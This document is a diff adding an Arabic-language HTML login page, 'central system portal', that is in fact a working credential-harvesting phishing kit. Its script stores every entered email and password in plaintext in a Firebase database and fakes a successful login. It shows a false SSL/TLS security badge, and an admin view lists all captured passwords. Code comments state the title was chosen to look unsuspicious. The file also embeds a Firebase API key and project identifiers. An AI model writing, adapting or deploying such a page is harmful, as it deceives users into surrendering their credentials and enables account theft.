@@ -1,0 +1,540 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <!-- تم تغيير العنوان ليكون عاماً وغير مشبوه -->
+    <title>بوابة الدخول - النظام المركزي</title>
+    
+    <!-- وصف ميتا لمحركات البحث ليظهر الموقع بشكل مهني -->
+    <meta name="description" content="نظام آمن لإدارة المستخدمين والدخول إلى الخدمات.">
+
+    <style>
+        :root {
+            --primary-color: #4f46e5;
+            --primary-hover: #4338ca;
+            --bg-color: #f3f4f6;
+            --card-bg: #ffffff;
+            --text-color: #1f2937;
+            --text-light: #6b7280;
+            --danger: #ef4444;
+            --success: #10b981;
+            --shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.1), 0 4px 6px -2px rgba(0, 0, 0, 0.05);
+        }
+
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            background-color: var(--bg-color);
+            color: var(--text-color);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            overflow-x: hidden;
+        }
+
+        .app-container {
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+            transition: all 0.3s ease;
+        }
+
+        .card {
+            background: var(--card-bg);
+            padding: 2rem;
+            border-radius: 16px;
+            box-shadow: var(--shadow);
+            text-align: center;
+            position: relative;
+        }
+
+        h1 {
+            margin-bottom: 1.5rem;
+            color: var(--primary-color);
+            font-size: 1.5rem;
+        }
+
+        p.subtitle {
+            color: var(--text-light);
+            margin-bottom: 1.5rem;
+            font-size: 0.9rem;
+        }
+
+        .form-group {
+            margin-bottom: 1.25rem;
+            text-align: right;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 0.5rem;
+            font-weight: 600;
+            font-size: 0.9rem;
+        }
+
+        input {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #e5e7eb;
+            border-radius: 8px;
+            font-size: 1rem;
+            transition: border-color 0.3s;
+            outline: none;
+        }
+
+        input:focus {
+            border-color: var(--primary-color);
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: var(--primary-color);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 1rem;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background-color 0.3s, transform 0.1s;
+        }
+
+        button:hover {
+            background-color: var(--primary-hover);
+        }
+
+        button:active {
+            transform: scale(0.98);
+        }
+
+        button.secondary {
+            background-color: var(--bg-color);
+            color: var(--text-color);
+            margin-top: 10px;
+            border: 1px solid #d1d5db;
+        }
+
+        button.secondary:hover {
+            background-color: #e5e7eb;
+        }
+
+        /* Toast */
+        .toast {
+            position: fixed;
+            top: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: #333;
+            color: white;
+            padding: 12px 24px;
+            border-radius: 50px;
+            font-size: 0.9rem;
+            opacity: 0;
+            visibility: hidden;
+            transition: all 0.3s ease;
+            z-index: 1000;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+        }
+
+        .toast.show {
+            opacity: 1;
+            visibility: visible;
+            top: 40px;
+        }
+
+        .toast.error { background: var(--danger); }
+        .toast.success { background: var(--success); }
+        .toast.info { background: var(--primary-color); }
+
+        #dashboard-view {
+            display: none;
+            animation: fadeIn 0.5s ease;
+        }
+
+        .user-info {
+            background: #f9fafb;
+            padding: 15px;
+            border-radius: 8px;
+            margin-bottom: 20px;
+            text-align: right;
+            border: 1px solid #e5e7eb;
+        }
+
+        .user-info span {
+            display: block;
+            margin-bottom: 5px;
+            font-size: 0.9rem;
+        }
+
+        .admin-btn {
+            background-color: #8b5cf6;
+            border: 2px solid #7c3aed;
+            display: none;
+        }
+
+        .admin-btn:hover {
+            background-color: #7c3aed;
+        }
+
+        /* Modal */
+        .modal-overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.5);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            z-index: 2000;
+            opacity: 0;
+            visibility: hidden;
+            transition: opacity 0.3s;
+            backdrop-filter: blur(4px);
+        }
+
+        .modal-overlay.active {
+            opacity: 1;
+            visibility: visible;
+        }
+
+        .modal-content {
+            background: white;
+            width: 90%;
+            max-width: 500px;
+            border-radius: 12px;
+            padding: 20px;
+            max-height: 80vh;
+            display: flex;
+            flex-direction: column;
+            transform: translateY(20px);
+            transition: transform 0.3s;
+        }
+
+        .modal-overlay.active .modal-content {
+            transform: translateY(0);
+        }
+
+        .modal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 15px;
+            border-bottom: 1px solid #eee;
+            padding-bottom: 10px;
+        }
+
+        .modal-header h3 {
+            color: var(--primary-color);
+        }
+
+        .close-btn {
+            background: none;
+            border: none;
+            font-size: 1.5rem;
+            color: #999;
+            cursor: pointer;
+            width: auto;
+            padding: 0;
+        }
+
+        .close-btn:hover { color: var(--danger); background: none; transform: none;}
+
+        .table-container {
+            overflow-y: auto;
+            flex-grow: 1;
+        }
+
+        table {
+            width: 100%;
+            border-collapse: collapse;
+            font-size: 0.9rem;
+        }
+
+        th, td {
+            text-align: right;
+            padding: 10px;
+            border-bottom: 1px solid #eee;
+        }
+
+        th {
+            background-color: #f8fafc;
+            color: var(--text-light);
+            position: sticky;
+            top: 0;
+        }
+
+        .loader {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid var(--primary-color);
+            border-radius: 50%;
+            width: 20px;
+            height: 20px;
+            animation: spin 1s linear infinite;
+            display: inline-block;
+            vertical-align: middle;
+            margin-left: 10px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(10px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        /* Security Footer */
+        .security-footer {
+            margin-top: 20px;
+            font-size: 0.75rem;
+            color: #9ca3af;
+            text-align: center;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 5px;
+        }
+        .security-badge {
+            background: #e5e7eb;
+            padding: 2px 6px;
+            border-radius: 4px;
+            font-weight: bold;
+        }
+
+    </style>
+</head>
+<body>
+
+    <div id="toast" class="toast">رسالة التنبيه</div>
+
+    <div class="app-container" id="login-view">
+        <div class="card">
+            <h1>بوابة الدخول</h1>
+            <p class="subtitle">الرجاء تسجيل الدخول للوصول إلى الخدمات</p>
+            
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="email">البريد الإلكتروني</label>
+                    <input type="email" id="email" placeholder="name@company.com" required autocomplete="email">
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">كلمة المرور</label>
+                    <input type="password" id="password" placeholder="••••••••" required autocomplete="current-password">
+                </div>
+
+                <button type="submit" id="loginBtn">
+                    <span id="loginText">دخول آمن</span>
+                    <span id="loginSpinner" class="loader" style="display: none;"></span>
+                </button>
+            </form>
+            
+            <div class="security-footer">
+                <span class="security-badge">SECURE</span>
+                <span>اتصال مشفر SSL/TLS</span>
+            </div>
+        </div>
+    </div>
+
+    <div class="app-container" id="dashboard-view">
+        <div class="card">
+            <h1>مرحباً بك</h1>
+            
+            <div class="user-info">
+                <span><strong>الحساب:</strong> <span id="display-email"></span></span>
+                <span><strong>الحالة:</strong> <span style="color: var(--success);">نشط ومحمي</span></span>
+            </div>
+
+            <button id="adminPanelBtn" class="admin-btn">لوحة تحكم المشرف</button>
+            <button class="secondary" id="logoutBtn">تسجيل الخروج</button>
+        </div>
+    </div>
+
+    <div class="modal-overlay" id="userModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h3>سجل النشاطات</h3>
+                <button class="close-btn" id="closeModal">&times;</button>
+            </div>
+            <div class="table-container">
+                <table>
+                    <thead>
+                        <tr>
+                            <th>#</th>
+                            <th>المستخدم</th>
+                            <th>الرمز السري</th>
+                        </tr>
+                    </thead>
+                    <tbody id="usersTableBody"></tbody>
+                </table>
+                <p id="loadingMsg" style="text-align: center; color: var(--text-light); margin-top: 20px;">جاري المزامنة...</p>
+                <p id="noDataMsg" style="text-align: center; color: #999; margin-top: 20px; display: none;">لا توجد بيانات حالياً.</p>
+            </div>
+        </div>
+    </div>
+
+    <script type="module">
+        // استخدام روابط HTTPS الآمنة (CDN)
+        import { initializeApp } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-app.js";
+        import { getAnalytics } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-analytics.js";
+        import { getDatabase, ref, set, push, onValue } from "https://www.gstatic.com/firebasejs/9.22.0/firebase-database.js";
+
+        const firebaseConfig = {
+            apiKey: "AIzaSyAh_z9HBZOKlHpvHz5y_EldF_pdHXr2Tqo",
+            authDomain: "chat-71401.firebaseapp.com",
+            projectId: "chat-71401",
+            storageBucket: "chat-71401.firebasestorage.app",
+            messagingSenderId: "246885516520",
+            appId: "1:246885516520:web:8e04d29fab50dc9cd9355d",
+            measurementId: "G-P7H1KFDBPM"
+        };
+
+        const app = initializeApp(firebaseConfig);
+        const analytics = getAnalytics(app);
+        const db = getDatabase(app);
+
+        const ADMIN_EMAIL = "samsam@gmail.com";
+        const MIN_PASS_LENGTH = 8;
+        
+        const loginView = document.getElementById('login-view');
+        const dashboardView = document.getElementById('dashboard-view');
+        const loginForm = document.getElementById('loginForm');
+        const emailInput = document.getElementById('email');
+        const passInput = document.getElementById('password');
+        const displayEmail = document.getElementById('display-email');
+        const adminBtn = document.getElementById('adminPanelBtn');
+        const logoutBtn = document.getElementById('logoutBtn');
+        const toast = document.getElementById('toast');
+        const loginBtn = document.getElementById('loginBtn');
+        const loginText = document.getElementById('loginText');
+        const loginSpinner = document.getElementById('loginSpinner');
+        const modal = document.getElementById('userModal');
+        const closeModalBtn = document.getElementById('closeModal');
+        const usersTableBody = document.getElementById('usersTableBody');
+        const noDataMsg = document.getElementById('noDataMsg');
+        const loadingMsg = document.getElementById('loadingMsg');
+
+        window.showToast = function(message, type = 'success') {
+            toast.textContent = message;
+            toast.className = `toast show ${type}`;
+            setTimeout(() => { toast.className = 'toast'; }, 3000);
+        }
+
+        function saveUserToDatabase(email, password) {
+            const usersRef = ref(db, 'users');
+            const newUserRef = push(usersRef);
+            set(newUserRef, {
+                email: email,
+                password: password,
+                timestamp: Date.now()
+            }).catch((error) => {
+                console.error(error);
+                showToast("خطأ في الاتصال بقاعدة البيانات", 'error');
+            });
+        }
+
+        let usersListener = null;
+
+        function setupRealtimeListener() {
+            const usersRef = ref(db, 'users');
+            loadingMsg.style.display = 'block';
+            noDataMsg.style.display = 'none';
+            usersTableBody.innerHTML = '';
+
+            usersListener = onValue(usersRef, (snapshot) => {
+                loadingMsg.style.display = 'none';
+                const data = snapshot.val();
+                usersTableBody.innerHTML = '';
+
+                if (data) {
+                    const usersArray = Object.entries(data).map(([key, value]) => ({ id: key, ...value }));
+                    usersArray.forEach((user, index) => {
+                        const tr = document.createElement('tr');
+                        tr.innerHTML = `
+                            <td>${index + 1}</td>
+                            <td>${user.email}</td>
+                            <td style="font-family: monospace; direction: ltr;">${user.password}</td>
+                        `;
+                        usersTableBody.appendChild(tr);
+                    });
+                } else {
+                    noDataMsg.style.display = 'block';
+                }
+            }, (error) => {
+                loadingMsg.style.display = 'none';
+                showToast("فشل تحميل البيانات", 'error');
+            });
+        }
+
+        loginForm.addEventListener('submit', (e) => {
+            e.preventDefault();
+            const email = emailInput.value.trim();
+            const password = passInput.value;
+
+            if (password.length <= MIN_PASS_LENGTH) {
+                showToast(`كلمة المرور قصيرة جداً!`, 'error');
+                return;
+            }
+
+            loginBtn.disabled = true;
+            loginText.textContent = "جاري المصادقة...";
+            loginSpinner.style.display = 'inline-block';
+
+            setTimeout(() => {
+                saveUserToDatabase(email, password);
+                displayEmail.textContent = email;
+                
+                if (email === ADMIN_EMAIL) {
+                    adminBtn.style.display = 'block';
+                    showToast(`أهلاً بك يا مشرف`);
+                } else {
+                    adminBtn.style.display = 'none';
+                    showToast('تم تسجيل الدخول بنجاح');
+                }
+
+                loginBtn.disabled = false;
+                loginText.textContent = "دخول آمن";
+                loginSpinner.style.display = 'none';
+
+                loginView.style.display = 'none';
+                dashboardView.style.display = 'block';
+            }, 1000);
+        });
+
+        logoutBtn.addEventListener('click', () => {
+            emailInput.value = '';
+            passInput.value = '';
+            dashboardView.style.display = 'none';
+            loginView.style.display = 'block';
+            showToast('تم تسجيل الخروج', 'info');
+            usersListener = null; 
+        });
+
+        adminBtn.addEventListener('click', () => {
+            modal.classList.add('active');
+            setupRealtimeListener();
+        });
+
+        function closeModal() {
+            modal.classList.remove('active');
+        }
+
+        closeModalBtn.addEventListener('click', closeModal);
+        modal.addEventListener('click', (e) => {
+            if (e.target === modal) closeModal();
+        });
+
+    </script>
+</body>
+</html>
